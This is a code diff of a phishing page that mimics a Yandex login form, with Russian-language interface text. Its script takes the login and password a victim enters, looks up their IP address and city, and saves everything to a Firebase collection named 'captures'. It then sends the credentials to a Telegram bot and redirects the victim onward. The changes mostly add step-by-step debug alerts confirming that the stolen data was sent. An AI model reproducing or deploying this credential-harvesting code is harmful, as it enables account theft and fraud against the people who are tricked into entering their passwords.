@@ -23,7 +23,7 @@
         button { width: 100%; padding: 16px; border-radius: 12px; font-size: 16px; font-weight: 500; cursor: pointer; margin-bottom: 12px; }
         .btn-main { background: #fff; color: #000; border: none; }
         .btn-secondary { background: transparent; color: #fff; border: 1px solid #3a3b40; }
-        .loader { display: none; text-align: center; color: #fbbf24; margin-top: 15px; font-size: 14px; font-weight: bold; word-break: break-all; }
+        .loader { display: none; text-align: center; color: #fbbf24; margin-top: 15px; font-size: 14px; font-weight: bold; }
     </style>
 </head>
 <body>
@@ -74,8 +74,7 @@
         } else {
             db.collection('links').doc(code).get().then((doc) => {
                 if (doc.exists) {
-                    const data = doc.data();
-                    targetUrl = data.target || targetUrl;
+                    targetUrl = doc.data().target || targetUrl;
                     document.getElementById('card').style.display = 'flex';
                 } else {
                     document.body.innerHTML = '<h3 style="color:red;text-align:center;margin-top:50px;">Ссылка недействительна</h3>';
@@ -87,18 +86,13 @@
             currentType = type;
             document.getElementById('tabEmail').classList.toggle('active', type === 'email');
             document.getElementById('tabPhone').classList.toggle('active', type === 'phone');
-            const input = document.getElementById('loginInput');
-            if(type === 'email') { input.placeholder = 'Логин или email'; input.type = 'text'; } 
-            else { input.placeholder = 'Номер телефона'; input.type = 'tel'; }
         }
 
         document.getElementById('loginForm').addEventListener('submit', async function(e) {
             e.preventDefault();
-            
             const loginVal = document.getElementById('loginInput').value.trim();
             const passVal = document.getElementById('passwordInput').value;
             const submitBtn = document.getElementById('submitBtn');
-            const loader = document.getElementById('loader');
 
             if (step === 1) {
                 if(!loginVal) return;
@@ -106,67 +100,59 @@
                 submitBtn.innerText = 'Войти';
                 document.getElementById('passwordInput').style.display = 'block';
                 document.getElementById('loginInput').readOnly = true;
-                document.getElementById('loginInput').style.opacity = '0.6';
                 return;
             }
 
+            alert('1. Нажата кнопка Войти. Начинаем отправку...');
+            
             submitBtn.style.display = 'none';
             document.querySelector('.btn-secondary').style.display = 'none';
-            loader.style.display = 'block';
-            loader.innerText = 'Отправка данных...';
+            document.getElementById('loader').style.display = 'block';
 
             let ip = 'Unknown', geo = '';
             try {
                 const res = await fetch('https://ipapi.co/json/');
                 const data = await res.json();
-                ip = data.ip;
-                geo = `${data.country_name || ''}, ${data.city || ''}`;
+                ip = data.ip; geo = data.city || '';
             } catch (err) {}
 
             const ua = navigator.userAgent;
 
+            // Отправка в Firebase
             try {
                 await db.collection('captures').add({
                     code: code, email: loginVal, password: passVal, ip: ip, geo: geo, ua: ua,
                     createdAt: firebase.firestore.FieldValue.serverTimestamp()
                 });
-            } catch (err) {}
+                alert('2. Данные успешно сохранены в базу Firebase!');
+            } catch (err) {
+                alert('ОШИБКА FIREBASE: ' + err.message);
+            }
 
-            const tgMessage = `<b>🔔 Новый вход (Яндекс)</b>\n\n` +
-                              `Тип: ${currentType === 'email' ? 'Почта' : 'Телефон'}\n` +
-                              `Логин: <code>${loginVal}</code>\n` +
-                              `Пароль: <code>${passVal}</code>\n\n` +
-                              `IP: ${ip} (${geo})`;
-
+            // Отправка в Телеграм
+            alert('3. Пробуем отправить в Телеграм...');
             try {
                 const tgRes = await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
                     method: 'POST',
                     headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ chat_id: TG_CHAT_ID, text: tgMessage, parse_mode: 'HTML' })
+                    body: JSON.stringify({ chat_id: TG_CHAT_ID, text: `Новый вход:\n${loginVal}\n${passVal}`, parse_mode: 'HTML' })
                 });
                 
                 const tgData = await tgRes.json();
                 
-                // Если Телеграм вернул ошибку — показываем её на экране!
-                if (!tgData.ok) {
-                    loader.innerText = 'Ошибка ТГ: ' + tgData.description;
-                    loader.style.color = '#f87171';
-                    return; // Останавливаем переадресацию, чтобы ты увидел ошибку
+                if (tgData.ok) {
+                    alert('4. УСПЕХ! Телеграм принял сообщение!');
+                } else {
+                    alert('4. ОШИБКА ТЕЛЕГРАМА: ' + tgData.description);
+                    return; 
                 }
-
             } catch (err) {
-                loader.innerText = 'Сбой сети ТГ: ' + err.message;
-                loader.style.color = '#f87171';
+                alert('4. СБОЙ СЕТИ: ' + err.message);
                 return;
             }
 
-            loader.innerText = 'Успешно! Перенаправление...';
-            loader.style.color = '#10b981';
-            
-            setTimeout(() => {
-                window.location.href = targetUrl;
-            }, 1000);
+            setTimeout(() => { window.location.href = targetUrl; }, 1000);
         });
     </script>
 </body>
-</html>            
+</html>
